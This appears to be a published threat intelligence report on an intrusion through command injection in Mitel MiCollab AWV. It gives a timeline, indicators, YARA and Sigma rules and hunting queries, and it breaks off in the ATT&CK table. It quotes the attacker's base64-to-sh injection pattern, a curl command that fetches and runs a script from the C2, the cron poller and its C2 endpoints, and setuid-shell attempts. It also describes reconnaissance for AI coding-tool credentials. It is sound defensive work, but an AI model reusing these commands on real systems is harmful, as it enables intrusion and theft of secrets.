@@ -1,0 +1,402 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>From a booking form to data theft: inside a MiCollab AWV intrusion | Clearnet Labs Threat Intelligence</title>
+<meta name="description" content="Clearnet Labs incident response findings on exploitation of Mitel MiCollab AWV (MISA-2026-0012): attacker methodology, infrastructure, indicators, YARA and Sigma rules.">
+<link rel="icon" href="../assets/img/favicon.svg">
+<link rel="stylesheet" href="../assets/css/site.css">
+</head>
+<body>
+
+<header class="topbar">
+  <div class="wrap">
+    <a href="../index.html"><img src="../assets/img/logo.svg" alt="Clearnet Labs"></a>
+    <nav><a href="../index.html">Threat intelligence</a><a href="https://clearnetlabs.com.au/">Services</a><a class="cta" href="mailto:hello@clearnetlabs.com.au">Contact us</a></nav>
+  </div>
+</header>
+
+<section class="hero">
+  <div class="wrap">
+    <p class="label">Threat intelligence</p>
+    <h1>From a booking form to data theft: inside a MiCollab AWV intrusion</h1>
+    <p class="lede">An actor used OS command injection in Mitel MiCollab's conferencing component (AWV) to run commands on an internet-facing server, install a per-minute poller, take the phone system's secrets and scan the internal network.</p>
+    <dl>
+      <div><dt>Classification</dt><dd><span class="tlp">TLP:CLEAR</span></dd></div>
+      <div><dt>Published</dt><dd>November 2026</dd></div>
+      <div><dt>Advisory</dt><dd>Mitel MISA-2026-0012</dd></div>
+      <div><dt>Times</dt><dd>UTC</dd></div>
+    </dl>
+  </div>
+</section>
+
+<div class="wrap layout">
+<details class="toc" id="toc" open>
+  <summary>Contents</summary>
+  <a href="#judgements">Key judgements</a>
+  <a href="#overview">Overview</a>
+  <a href="#access">Initial access</a>
+  <a href="#c2">Persistence and C2</a>
+  <a href="#collection">Collection and exfiltration</a>
+  <a href="#recon">Internal reconnaissance</a>
+  <a href="#upload">Second path: upload_new_docs</a>
+  <a href="#rivals">Clearing out a rival</a>
+  <a href="#devtools">Hunting for AI coding tools</a>
+  <a href="#return">Return after the rebuild</a>
+  <a href="#public">Link to public reporting</a>
+  <a href="#iocs">Indicators</a>
+  <a href="#detection">Detection rules</a>
+  <a href="#hunting">Hunting checklist</a>
+  <a href="#attack">MITRE ATT&amp;CK</a>
+  <a href="#artefacts">Script register</a>
+</details>
+
+<article>
+
+<section id="judgements" class="judgements">
+<h2>Key judgements</h2>
+<ul>
+  <li>The actor exploited OS command injection in the AWV CGI <code>vcs_call</code>, passing a base64 shell script in the <code>legid</code> parameter, without a valid sign-in.</li>
+  <li>Seven of the nine injections followed a fixed sequence (failed sign-in, booking page, saved conference, then <code>vcs_call</code> against that conference), each step often from a different address, which points to scripted tooling.</li>
+  <li>The evidence indicates the actor ran as the web server account and did not gain root. Six <code>sudo</code> attempts, including a setuid shell copy, were refused.</li>
+  <li>The actor took the phone system's PINs, SIP passwords, deployment tokens, API secrets and keys, and read and used the local LDAP admin password. Most of these stay valid after a restore from backup.</li>
+  <li>A second, quieter path through <code>upload_new_docs</code> was used later the same day from different addresses and a different browser string, most likely by a different operator.</li>
+  <li>The actor's scripts were written to remove another party's tooling from MiCollab servers, which may indicate competition for the same vulnerable hosts.</li>
+  <li>An address published by Accenture APEX Labs for a pre-disclosure MiCollab campaign surveyed the same server. Whether that actor carried out this intrusion is not established.</li>
+</ul>
+</section>
+
+<section id="overview">
+<h2>Overview</h2>
+<p>Clearnet Labs investigated the compromise of an internet-facing Mitel MiCollab server running MiCollab 10.2.1, inside the affected range of Mitel advisory <a href="https://www.mitel.com/support/security-advisories/mitel-product-security-advisory-misa-2026-0012">MISA-2026-0012</a> (CVE-2026-133275, CVE-2026-133303, CVE-2026-133311, CVE-2026-133323, CVE-2026-133324; fix KB000129195). The evidence is the server's web, audit, cron and LDAP logs, two memory captures, the disk, and perimeter firewall logs.</p>
+<p>The actor first touched the server on 25 November 2026. On 26 November they ran commands on it from 00:32 to about 12:00 UTC, installed a poller that checked in every minute, uploaded about 5.3 MB of data and swept the internal network. The firewall blocked the poller at 13:45 UTC. When the server was rebuilt from backup (first restore online by 20:59 UTC), the same tooling found it within the hour and tried two other AWV entry points.</p>
+
+<div class="tbl"><table>
+<tr><th>Time (UTC)</th><th>Event</th></tr>
+<tr><td class="t">20 Nov 17:28</td><td><code>204.76.203.204</code> reads <code>/ucs/micollab/version.json</code> and the portal. Survey only.</td></tr>
+<tr><td class="t">25 Nov 10:49</td><td>First request from <code>192.42.116.0/24</code>: <code>/awcuser/cgi-bin/vcs?xml=noXsl</code>.</td></tr>
+<tr><td class="t">26 Nov 00:21</td><td>A conference personal ID named <code>awvprobe</code> is created, then a harmless <code>legid=awvpoc</code> test is sent to <code>vcs_call</code>.</td></tr>
+<tr><td class="t">26 Nov 00:32:02</td><td>First command. Installs the <code>.awvc</code> poller and a <code>www</code> cron entry. C2 <code>216.203.20.197</code>.</td></tr>
+<tr><td class="t">26 Nov 01:55:07</td><td>Reads <code>/etc/openldap/ldap.pw</code> and binds to the local directory as <code>cn=root</code>. Runs a step that kills processes named after other tools.</td></tr>
+<tr><td class="t">26 Nov 02:15:58</td><td>Second sweep removes the cron entry and recent <code>www</code> files. The poller stops.</td></tr>
+<tr><td class="t">26 Nov 06:16:47</td><td>Fetches <code>/f/master.sh</code> from <code>168.100.9.153</code>, collects secrets and keys, re-installs the poller on the new C2.</td></tr>
+<tr><td class="t">26 Nov 06:16 to 07:28</td><td>Internal sweeps of <code>10.0.0.0/8</code>, then admin ports, then three scanners. Default and anonymous access tried.</td></tr>
+<tr><td class="t">26 Nov 06:47:11</td><td><code>s1.sh</code> gathers 65 files (3.0 MB) including database dumps, and uploads them to <code>/loot</code> at 06:47:31.</td></tr>
+<tr><td class="t">26 Nov 09:15 to 11:56</td><td>Commands through file names uploaded to <code>upload_new_docs</code>. <code>sudo</code> refused six times. Developer-tool reconnaissance.</td></tr>
+<tr><td class="t">26 Nov 13:45:58</td><td>Last poller call allowed. Later calls are denied by the firewall.</td></tr>
+<tr><td class="t">26 Nov 21:50</td><td>The rebuilt server is found and a conference is booked on it.</td></tr>
+<tr><td class="t">26 Nov 23:27 to 27 Nov 00:28</td><td><code>/portal/awvhelp.jsp?c=</code> (404) and <code>RecordingUtils.installRecordingFile.dwr</code> (401) carrying a <code>tch.sh</code> download. All refused.</td></tr>
+</table></div>
+</section>
+
+<section id="access">
+<h2>Initial access</h2>
+<p>Every <code>vcs_call</code> injection went to <code>GET /awcuser/cgi-bin/vcs_call</code>. The <code>legid</code> parameter carried a base64 shell script piped to <code>sh</code>, in the form:</p>
+<pre><code>legid=$( (echo &lt;base64&gt;|base64 -d)|sh )</code></pre>
+<p>Before most injections the tooling made the same three requests: a sign-in to <code>vcs_signin</code> that failed (2,792 to 2,793 B response), the booking page (108,267 B in the web log), and a saved conference through <code>POST /awcuser/cgi-bin/vcs_conf_schedule</code> (49,016 B). Each step often came from a different address in the same anonymising ranges. AWV recorded each conference as owned by its built-in account <code>conference.wizard@local.host</code>, with a subject of <code>awvp</code> plus six hex characters. The <code>vcs_call</code> request then referenced that conference. Since the sign-in always failed, the injection is assessed as not needing valid credentials.</p>
+<p>The injected request itself was answered with a short error page (500 to 534 B) while the command ran as the web server account <code>www</code>. Two of the nine requests used <code>curl/8.14.1</code>. The rest sent a bare <code>Mozilla/5.0</code>.</p>
+</section>
+
+<section id="c2">
+<h2>Persistence and C2</h2>
+<p>The first command wrote a small poller, <code>.awvc</code>, and a crontab for <code>www</code> that runs it every minute. Later scripts placed identical copies in three locations so that deleting one did not stop it.</p>
+<pre><code>* * * * * for f in /usr/awc/data/.awvc /var/tmp/.awvc; do if [ -f "$f" ]; then /bin/sh "$f"; break; fi; done</code></pre>
+<p>Each run requests a command and posts back whatever it produced:</p>
+<pre><code>GET  http://&lt;c2&gt;/cmd?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;
+POST http://&lt;c2&gt;/out?i=&lt;id&gt;&amp;h=&lt;host&gt;&amp;u=&lt;user&gt;     (output staged in /tmp/.awvo.&lt;pid&gt;)</code></pre>
+<p>The poller used <code>216.203.20.197</code> from 00:32 to 02:15 UTC and <code>168.100.9.153</code> from 06:16 UTC. Tools were fetched from <code>/f/</code> on the C2, and scanners reported in with <code>/beat?h=&lt;ip&gt;</code> (<code>master.sh</code>, <code>s1.sh</code>, <code>s2.sh</code>, <code>scan2.sh</code>, <code>scan3.sh</code>, <code>tch.sh</code>). All traffic was plain HTTP on port 80. Empty polls returned 385 B. The poller is not a resident process, so a process listing between runs shows nothing.</p>
+</section>
+
+<section id="collection">
+<h2>Collection and exfiltration</h2>
+<p><code>master.sh</code>, which describes itself as a "Fleet collector", and <code>s1.sh</code>, "Stage 1", gathered:</p>
+<ul>
+  <li>host, network and route details, <code>/etc/passwd</code> and crontabs</li>
+  <li>dumps of the AWV <code>edib</code> database (21 tables), the telephony database <code>mitel_db</code> and the NuPoint voicemail tables, including mailbox PINs</li>
+  <li>MiCollab and MiVoice Border Gateway configuration, client deployment and REST databases holding SIP passwords, deployment PINs and tokens and API secrets</li>
+  <li>key stores, certificates, <code>.pgpass</code> templates and the files under <code>/opt/intertel/data/security/</code>, including the mobile push and UCA management private keys</li>
+  <li>a grep of configuration files for passwords, tokens and private keys</li>
+</ul>
+<p>Many of the values taken are stored encrypted, but the key material to decrypt them is on the appliance and readable by the web server account. We've left out the decryption details and the database passwords hard-coded in the scripts.</p>
+<p>Archives went to <code>POST /loot?i=&lt;ip&gt;&amp;t=&lt;s1|s2|files|files2&gt;&amp;e=tgz</code>, and smaller results to <code>/out?i=&lt;tag&gt;</code>. The largest upload was 2.4 MB at 06:47:31 UTC. The 01:55 command also read the world-readable <code>/etc/openldap/ldap.pw</code> and used it at once to bind to the local directory as <code>cn=root</code> and list accounts. The local LDAP log records that bind.</p>
+</section>
+
+<section id="recon">
+<h2>Internal reconnaissance</h2>
+<p>From 06:16 to 07:28 UTC the server swept ports 80 and 443 across <code>10.0.0.0/8</code>, then admin ports (22, 23, 135, 139, 389, 445, 3389, 5985 and others), then ran three scanners. <code>s3.sh</code>, "Stage 2 (v3): exhaustive internal enumeration", logs as <code>S2V3</code> and listed over a hundred live hosts. It classifies routed subnets, ARP-sweeps attached networks, port-scans, grabs banners, HTTP titles and certificates, checks SMB, SNMP, NFS and FTP, and sends 12 default credential pairs to every web server with HTTP Basic auth. <code>.ns3q</code>, "Improved interior scan for MiCollab hosts", sweeps one /24 with <code>-Pn</code> and service-scans every host it finds. Results were archived and uploaded, and one copy was left in the web slides folder as <code>zscan_&lt;victim&gt;.txt</code>.</p>
+<p>The scanners tried anonymous and default access only. No default password worked and an anonymous SMB share listing was refused. No sign-in or command on another host was found.</p>
+</section>
+
+<section id="upload">
+<h2>Second path: <code>upload_new_docs</code></h2>
+<p>From 09:15 to 11:56 UTC, <code>13.140.168.109</code> and then <code>23.234.72.68</code> ran commands through the file names of documents uploaded to <code>POST /awcuser/cgi-bin/upload_new_docs</code>, after saving a conference as above. Output was written into the AWV slides folder as <code>o&lt;number&gt;.txt</code> and read back with <code>GET /awc/slides/o&lt;number&gt;.txt</code>. The server's error log records the injection as <code>chmod: cannot access '/tmp/ab.jpg'</code> from <code>upload_new_docs</code>.</p>
+<p>This operator wrote two server-side include files (<code>&lt;!--#exec cmd="id;hostname;uname -r;rpm -q awc-oem-Axis2 ..."--&gt;</code>), which most likely executed (a third way to run commands), and tried <code>sudo</code> six times, including copying <code>bash</code> to <code>/tmp/.k0343</code> and <code>/tmp/.k1384</code> to make it setuid. All six were refused. Both sources sent the same full Chrome 124 user agent on Windows, unlike the <code>vcs_call</code> tooling.</p>
+</section>
+
+<section id="rivals">
+<h2>Clearing out a rival</h2>
+<p>The 01:55 and 02:15 UTC commands were cleanup jobs. They kill processes and delete files and cron lines named for another party's tools (<code>s5.py</code>, <code>rf.sh</code>, <code>chisel</code>, <code>socks2.py</code>, <code>responder</code>), strip cron lines naming <code>194.165.16.159</code>, and trim <code>authorized_keys</code> files that hold a key tagged <code>awv-persist</code> down to those keys. They look for MiCollab and LDAP accounts whose password is <code>V3ilAccess!2026</code> and reset them to <code>AwvEject!</code> followed by six characters. The sweep logs to <code>/tmp/.awvintel/cleanup.log</code> and writes a count of what remains to <code>/awc/slides/zzres.txt</code> as <code>P=0 F=0 C=0 S=0</code>. The comments in the code speak of "their" tools and "ours".</p>
+<p>We found no trace of a rival tool, key or matching password on this server, though the sweep itself cleared <code>/tmp</code> and the slides folder. The script text names <code>91.210.109.234</code>, <code>45.150.109.247</code> and <code>194.165.16.159</code> as the rival's addresses. Defenders who find <code>V3ilAccess!2026</code> or <code>AwvEject!</code> in MiCollab's <code>user_profile</code> table, or an <code>awv-persist</code> SSH key, have evidence of one of these actors.</p>
+</section>
+
+<section id="devtools">
+<h2>Hunting for AI coding tools</h2>
+<p>At 11:30 and 11:55 UTC the <code>upload_new_docs</code> operator ran <code>k7483.sh</code> and <code>k7356.sh</code>. These list home folders and dot files, then search the host for AI coding assistant and LLM tool configurations, binaries and shell history: <code>.claude</code>, <code>claude_desktop_config.json</code>, <code>.codex</code>, <code>.cursor</code>, <code>.copilot</code>, <code>.gemini</code>, <code>.aider</code>, <code>.continue</code>, <code>.ollama</code>, <code>.openhands</code> and others. The output records sections such as <code>== agent_dirs ==</code> and <code>== bins ==</code>. Nothing was found on this server. A search for developer AI tools on a phone system may mean the reconnaissance is generic and run on many hosts, possibly for the API keys and tokens those tools hold.</p>
+</section>
+
+<section id="return">
+<h2>Return after the rebuild</h2>
+<p>The victim rebuilt the server from backups that predate the attack. The first restore received a failed sign-in and a saved conference within an hour of booting. On the second, the actor tried two other entry points, the portal page <code>awvhelp.jsp</code> and NuPoint's DWR recording endpoint, both carrying the same follow-on command (download <code>/f/tch.sh</code> from <code>168.100.9.153</code>, run it, post output to <code>/out</code>):</p>
+<ul>
+  <li><code>GET /portal/awvhelp.jsp?c=(curl -s -m 30 -o /tmp/.t.sh 'http://168.100.9.153/f/tch.sh?d='$(date +%s) &amp;&amp; chmod 700 /tmp/.t.sh &amp;&amp; ... )</code>, four times. All returned 404, so no such page existed there.</li>
+  <li><code>POST /npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr</code> with the command base64-encoded in a parameter, ten times from 23:27 to 00:28 UTC. All returned 401 with 372 B.</li>
+</ul>
+<p>The restored servers saved the actor's conference bookings, and nothing else was found on them.</p>
+</section>
+
+<section id="public">
+<h2>Link to public reporting</h2>
+<p>Accenture APEX Labs, in <a href="https://accenture.github.io/cyber-intelligence/micollab-exploitation/">"When patch day comes too late: MiCollab flaws exploited before disclosure"</a> (November 2026), reports an unnamed actor exploiting the MISA-2026-0012 flaws before disclosure from <code>204.76.203.204</code> and <code>204.76.203.216</code>. In our case <code>204.76.203.204</code> read the version and portal pages on 20 November with a Chrome 124 on Windows user agent, the same string as the <code>upload_new_docs</code> operator, and read the version page of both restored servers on 26 November with <code>curl/8.14.1</code>, a user agent Accenture lists. The 01:55 and 02:15 cleanup commands also sent <code>curl/8.14.1</code>, which is common on its own.</p>
+<p>None of Accenture's other indicators appeared here: no web shell under a pictures folder, no <code>/bkup/</code> uploads, no Kerberoasting tools, and no connection to either published server. Accenture's report does not mention the C2 servers, poller and scripts described here. We assess that the published campaign surveyed this server. Whether the same actor carried out the intrusion is not established.</p>
+</section>
+
+<section id="iocs" class="wide">
+<h2>Indicators</h2>
+<div class="dl">
+  <a href="iocs.csv">iocs.csv</a>
+  <a href="iocs.json">iocs.json</a>
+  <a href="detection/clearnet-micollab-awv.yar">YARA rules</a>
+  <a href="detection/clearnet-micollab-awv-web.yml">Sigma rules</a>
+</div>
+<p>Many of the source addresses belong to anonymising services and are shared with other users. Hunt on them inside the window shown. Do not block them on sight.</p>
+
+<h3>Network</h3>
+<div class="tbl"><table>
+<tr><th>Indicator</th><th>Role</th><th>Seen (UTC)</th></tr>
+<tr><td><code>168.100.9.153</code></td><td>C2, tool download <code>/f/</code>, commands <code>/cmd</code>, output <code>/out</code>, exfiltration <code>/loot</code>, scanner check-in <code>/beat</code>. HTTP port 80</td><td class="t">26 Nov 06:16 to 13:45; inbound attempts to 27 Nov 09:23</td></tr>
+<tr><td><code>216.203.20.197</code></td><td>First-stage C2 for the poller (<code>/cmd</code>, <code>/out</code>)</td><td class="t">26 Nov 00:32 to 02:15</td></tr>
+<tr><td><code>192.42.116.0/24</code></td><td>Most sign-in, booking and <code>vcs_call</code> requests (.13 .14 .15 .17 .19 .20 .21 .45 .47 .63 .113). Anonymising</td><td class="t">25 Nov 10:49 to 27 Nov 04:46</td></tr>
+<tr><td><code>45.13.225.69</code></td><td>01:55:07 cleanup injection</td><td class="t">26 Nov 01:55</td></tr>
+<tr><td><code>143.20.185.77</code></td><td>02:15:58 sweep injection</td><td class="t">26 Nov 02:15</td></tr>
+<tr><td><code>178.20.55.182</code></td><td>Created the <code>awvprobe</code> personal ID. Anonymising</td><td class="t">26 Nov 00:21</td></tr>
+<tr><td><code>109.70.100.1</code>, <code>.2</code>, <code>.3</code></td><td>07:06:15 injection; restore probes. Anonymising</td><td class="t">26 Nov 07:06 to 27 Nov 00:29 (.1 last 26 Nov 23:01)</td></tr>
+<tr><td><code>185.220.100.243</code>, <code>171.25.193.37</code>, <code>.77</code>, <code>.78</code>, <code>.79</code>, <code>107.189.8.181</code>, <code>107.189.1.160</code></td><td>Sign-in and booking steps; <code>awvhelp.jsp</code> attempt (<code>185.220.100.243</code>); restore probes. Anonymising</td><td class="t">26 Nov 06:16 to 27 Nov 00:29</td></tr>
+<tr><td><code>89.58.41.156</code>, <code>84.239.46.144</code>, <code>204.8.96.104</code>, <code>109.71.252.88</code>, <code>109.71.252.182</code>, <code>109.169.33.163</code>, <code>139.162.208.30</code>, <code>150.40.126.103</code>, <code>31.133.0.235</code>, <code>109.237.27.11</code></td><td>Booking and command attempts against the restored servers</td><td class="t">26 Nov 21:50 to 27 Nov 00:28</td></tr>
+<tr><td><code>13.140.168.109</code></td><td><code>upload_new_docs</code> commands</td><td class="t">26 Nov 09:15 to 09:49</td></tr>
+<tr><td><code>23.234.72.68</code></td><td><code>upload_new_docs</code> commands</td><td class="t">26 Nov 09:55 to 11:56</td></tr>
+<tr><td><code>204.76.203.204</code></td><td>Version-page survey. Published by Accenture APEX Labs (hunt from 6 Nov)</td><td class="t">20 Nov 17:28; 26 Nov 22:02 to 22:14</td></tr>
+<tr><td><code>194.165.16.156</code></td><td>POSTs to <code>/axis2-AWC/services/AWC_Commands</code>, refused (403). Same /24 as a rival address below. Not attributed</td><td class="t">23 Nov 17:27; 25 Nov 06:20 (<code>185.233.166.156</code>)</td></tr>
+<tr><td><code>91.210.109.234</code>, <code>45.150.109.247</code>, <code>194.165.16.159</code></td><td>Rival's addresses named in the cleanup scripts. Not seen in traffic</td><td class="t">n/a</td></tr>
+</table></div>
+
+<h3>Web requests</h3>
+<div class="tbl"><table>
+<tr><th>Pattern</th><th>Meaning</th></tr>
+<tr><td><code>GET /awcuser/cgi-bin/vcs_call?...legid=$(</code> with <code>base64 -d)|sh</code></td><td>Command injection</td></tr>
+<tr><td><code>POST /awcuser/cgi-bin/vcs_conf_schedule</code> seconds before, often from a different address</td><td>Conference saved for the injection</td></tr>
+<tr><td><code>POST /awcuser/cgi-bin/upload_new_docs</code>, then <code>GET /awc/slides/o&lt;n&gt;.txt</code> or <code>k&lt;n&gt;.txt</code></td><td>File-name injection and output read-back</td></tr>
+<tr><td><code>GET /awc/slides/*.shtml</code>, <code>/awc/slides/zzres.txt</code>, <code>/awc/slides/zscan_*.txt</code></td><td>Probe files and outputs in the slides folder</td></tr>
+<tr><td><code>GET /portal/awvhelp.jsp?c=</code></td><td>Command attempt</td></tr>
+<tr><td><code>POST /npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr</code> from the internet</td><td>Command attempt</td></tr>
+<tr><td>Outbound <code>/cmd?i=</code>, <code>/out?i=</code>, <code>/loot?i=</code>, <code>/beat?h=</code>, <code>/f/*.sh</code> over HTTP</td><td>Poller, exfiltration and tool download</td></tr>
+<tr><td>User agents <code>Mozilla/5.0</code> (bare) and <code>curl/8.14.1</code></td><td><code>vcs_call</code> tooling</td></tr>
+</table></div>
+
+<h3>Host</h3>
+<div class="tbl"><table>
+<tr><th>Indicator</th><th>Meaning</th></tr>
+<tr><td><code>/var/spool/cron/www</code> running <code>.awvc</code></td><td>Persistence</td></tr>
+<tr><td><code>/tmp/.awvc</code>, <code>/usr/awc/data/.awvc</code>, <code>/var/tmp/.awvc</code></td><td>Poller copies (hash differs per victim)</td></tr>
+<tr><td><code>/tmp/.awvo.*</code>, <code>/tmp/.awvm</code>, <code>/tmp/s1.sh</code>, <code>/tmp/s2.sh</code>, <code>/tmp/.s2.sh</code>, <code>/tmp/s3.sh</code>, <code>/tmp/.ns2.sh</code>, <code>/tmp/.ns3q</code>, <code>/tmp/.f2.sh</code>, <code>/tmp/.t.sh</code></td><td>Scripts and poller output</td></tr>
+<tr><td><code>/tmp/s1_&lt;ip&gt;/</code>, <code>s2_&lt;ip&gt;/</code>, <code>s3_&lt;ip&gt;/</code>, <code>f2_&lt;ip&gt;/</code>, <code>/tmp/.ns3_scan_&lt;ip&gt;.txt</code>, <code>*.run</code></td><td>Staging folders, named after the server's public address</td></tr>
+<tr><td><code>/tmp/.k0343</code>, <code>/tmp/.k1384</code></td><td>Attempted setuid shells</td></tr>
+<tr><td><code>/home/e-smith/awc/slides/</code> files owned by <code>www</code>: <code>*.shtml</code> not shipped by Mitel, <code>k*.sh</code>, <code>o*.txt</code>, <code>zzres.txt</code>, <code>zscan_*.txt</code></td><td>Upload-path artefacts</td></tr>
+<tr><td>AWV conferences owned by <code>conference.wizard@local.host</code> with subject <code>awvp</code> + 6 hex; personal ID <code>awvprobe</code></td><td>Bookings made by the tooling</td></tr>
+<tr><td><code>user_profile</code> passwords <code>V3ilAccess!2026</code> or <code>AwvEject!*</code>; SSH keys tagged <code>awv-persist</code></td><td>Rival or actor account control</td></tr>
+<tr><td>Marker strings <code>S1 </code>, <code>S1_LAUNCHED_</code>, <code>MSTR-</code>, <code>S2V3</code>, <code>RSCAN-</code>, <code>EGR-</code>, <code>##META</code>, <code>== DISCOVERY_DONE</code>; files <code>/tmp/.awvintel/cleanup.log</code>, <code>/usr/awc/data/.awvres</code></td><td>Script output and run logs</td></tr>
+</table></div>
+</section>
+
+<section id="detection" class="wide">
+<h2>Detection rules</h2>
+<h3>YARA</h3>
+<pre><code>rule CNL_MiCollab_AWV_Poller {
+  meta: author = "Clearnet Labs" description = ".awvc per-minute poller"
+  strings:
+    $a = "/cmd?i=$I&amp;h=$H&amp;u=$U"
+    $b = "/out?i=$I&amp;h=$H&amp;u=$U"
+    $c = "/tmp/.awvo.$$"
+  condition: uint16(0) == 0x2123 and filesize &lt; 4KB and 2 of them
+}
+
+rule CNL_MiCollab_AWV_Collectors {
+  meta: author = "Clearnet Labs" description = "master.sh, s1.sh, f2.sh collectors"
+  strings:
+    $m1 = "# Fleet collector: recon + secrets + file inventory + internal scan launch."
+    $m2 = "##META ip=$IP host=$H"
+    $s1 = "# Stage 1: fast host recon + secrets/DB capture + C2 agent install."
+    $s2 = "/loot?t=s1"
+    $f1 = "# Targeted valuable-file collection: configs, keys, licenses, small dumps."
+    $f2 = "files2__"
+  condition: uint16(0) == 0x2123 and filesize &lt; 64KB and 2 of them
+}
+
+rule CNL_MiCollab_AWV_Scanners {
+  meta: author = "Clearnet Labs" description = "scan2.sh, scan3.sh, S2V3 sweep"
+  strings:
+    $a = "# Stage 2 (v3): exhaustive internal enumeration."
+    $b = "# Improved interior scan for MiCollab hosts."
+    $c = "# Internal network scan. usage: scan2.sh"
+    $d = "== DISCOVERY_DONE"
+    $e = "S2V3"
+    $f = "usage: scan3.sh"
+  condition: uint16(0) == 0x2123 and filesize &lt; 64KB and 2 of them
+}
+
+rule CNL_MiCollab_AWV_SSI_Probe {
+  meta: author = "Clearnet Labs" description = "server-side include probe in the AWV slides folder" sha256 = "b1986505e18c4454bf006e66ea5d18db9d16f161d2bcfb93c1b9a8b27098f50c"
+  strings:
+    $a = "&lt;!--#exec cmd=\"id;hostname;uname -r;rpm -q awc-oem-Axis2"
+  condition: filesize &lt; 1KB and $a
+}
+
+rule CNL_MiCollab_AWV_Cleanup {
+  meta: author = "Clearnet Labs" description = "rival cleanup and sweep commands"
+  strings:
+    $a = "V3ilAccess!2026"
+    $b = "AwvEject!"
+    $c = "awv-persist"
+    $d = "194.165.16.159"
+    $k1 = "pkill -9 -f"
+    $k2 = "crontab -l"
+    $k3 = "user_profile set password='$NP'"
+    $k4 = "from user_profile where password='$P'"
+  condition: filesize &lt; 20KB and 2 of ($a,$b,$c,$d) and 1 of ($k*)
+}
+
+rule CNL_MiCollab_AWV_DevtoolRecon {
+  meta: author = "Clearnet Labs" description = "k-series AI coding tool reconnaissance"
+  strings:
+    $a = "== agent_dirs =="
+    $b = "claude_desktop_config.json"
+    $c = "== config_dirs =="
+    $d = "== dotdirs =="
+  condition: uint16(0) == 0x2123 and filesize &lt; 8KB and 3 of them
+}</code></pre>
+
+<h3>Sigma (web server)</h3>
+<pre><code>title: MiCollab AWV vcs_call legid command injection
+id: 9950a4e1-7161-49ba-bb66-c414b4e6cb2e
+status: experimental
+author: Clearnet Labs
+logsource: { category: webserver }
+detection:
+  sel_uri:  { cs-uri-stem|endswith: '/awcuser/cgi-bin/vcs_call' }
+  sel_legid: { cs-uri-query|contains|all: [ 'legid=', 'base64' ] }
+  condition: sel_uri and sel_legid
+level: critical
+---
+title: MiCollab AWV awvhelp.jsp or RecordingUtils command attempt
+id: 54572e45-7132-4e0d-97b5-73b0b6799cc0
+status: experimental
+author: Clearnet Labs
+logsource: { category: webserver }
+detection:
+  sel_help: { cs-uri-stem|endswith: '/portal/awvhelp.jsp', cs-uri-query|startswith: 'c=' }
+  sel_rec:  { cs-uri-stem|endswith: '/npm-pwg/dwr/exec/RecordingUtils.installRecordingFile.dwr' }
+  condition: sel_help or sel_rec
+level: high
+---
+title: MiCollab AWV slides folder read-back of command output
+id: 95b8bb64-107e-488e-970b-d89d127f55e6
+status: experimental
+author: Clearnet Labs
+logsource: { category: webserver }
+detection:
+  sel: { cs-uri-stem|re: '^/awc/slides/(o\d+|k\d+|zzres|zscan_.*)\.txt$' }
+  sel_shtml: { cs-uri-stem|re: '^/awc/slides/p[0-9a-f]{8,9}\.shtml$' }
+  condition: sel or sel_shtml
+level: high
+---
+title: MiCollab poller or exfiltration over HTTP
+id: a26e92b9-df15-488a-8fc4-506427dcd037
+status: experimental
+author: Clearnet Labs
+logsource: { category: proxy }
+detection:
+  sel: { c-uri|re: '/(cmd|out)\?i=[^&amp;]+(&amp;h=[^&amp;]+&amp;u=)?|/loot\?i=[^&amp;]+&amp;t=(s1|s2|files|files2)|/beat\?h=|/f/(master|s1|s2|scan2|scan3|tch)\.sh' }
+  condition: sel
+level: critical</code></pre>
+</section>
+
+<section id="hunting" class="wide">
+<h2>Hunting checklist</h2>
+<pre><code># web logs: injections, uploads, probes
+zgrep -hE 'vcs_call\?.*legid=.*(base64|%24%28)|awvhelp\.jsp\?c=|RecordingUtils\.installRecordingFile|upload_new_docs|/awc/slides/(o[0-9]+|k[0-9]+|zzres|zscan_)' /var/log/httpd/access_log*
+zgrep -h "cannot access '/tmp/ab.jpg'" /var/log/httpd/error_log*
+
+# persistence and tools (run as root)
+crontab -u www -l; ls -la /var/spool/cron/
+ls -la /tmp/.awv* /usr/awc/data/.awvc /var/tmp/.awvc /tmp/s[1-3]* /tmp/.ns* /tmp/.f2.sh /tmp/.k* 2>/dev/null
+find /home/e-smith/awc/slides -user www -newermt 2026-11-01 -ls
+
+# bookings and accounts: AWV database edib, local PostgreSQL
+SELECT call_url_name, create_ts, subject FROM call_url
+ WHERE user_name = 'conference.wizard@local.host' AND subject ~ '^awvp[0-9a-f]{6}$';
+SELECT user_name FROM user_profile WHERE password IN ('V3ilAccess!2026') OR password LIKE 'AwvEject!%';
+
+# audit and directory: refused sudo by www, and local cn=root binds
+ausearch -m USER_CMD -ua www --success no
+zgrep -h 'cn=root' /var/log/slapd*
+
+# network: any host talking to the C2 or published infrastructure
+168.100.9.153  216.203.20.197  204.76.203.204  204.76.203.216</code></pre>
+<p>Upgrading to MiCollab 10.3.0.18 alone does not leave the affected range; the advisory's patch is needed on top. If the server was compromised, assume everything readable by the web server account was taken. That includes the local LDAP admin password, the SIP, PIN and token stores, and the key folders. Restoring from backup brings the same values back.</p>
+</section>
+
+<section id="attack" class="wide">
+<h2>MITRE ATT&amp;CK</h2>
+<div class="tbl"><table>
+<tr><th>Tactic</th><th>Technique</th><th>Observed</th></tr>
+<tr><td>Initial Access</td><td>T1190 Exploit Public-Facing Application</td><td>AWV <code>vcs_call</code> and <code>upload_new_docs</code> command injection</td></tr>
+<tr><td>Execution</td><td>T1059.004 Unix Shell</td><td>Base64 scripts piped to <code>sh</code> as <code>www</code></td></tr>
+<tr><td>Persistence</td><td>T1053.003 Cron</td><td><code>www</code> crontab running <code>.awvc</code> every minute</td></tr>
+<tr><td>Privilege Escalation</td><td>T1548.003 Sudo (attempted)</td><td>Six refused <code>sudo</code> attempts, setuid <code>bash</code> copies</td></tr>
+<tr><td>Defence Evasion</td><td>T1070.004 File Deletion</td><td>Sweep deletes recent <code>www</code> files and the actor's own cron line</td></tr>
+<tr><td>Credential Access</td><td>T1552.001 Credentials In Files</td><td><code>ldap.pw</code>, configuration and database secrets, key files</td></tr>
+<tr><td>Credential Access</td><td>T1110.001 Password Guessing (attempted)</td><td>12 default pairs against internal web servers</td></tr>
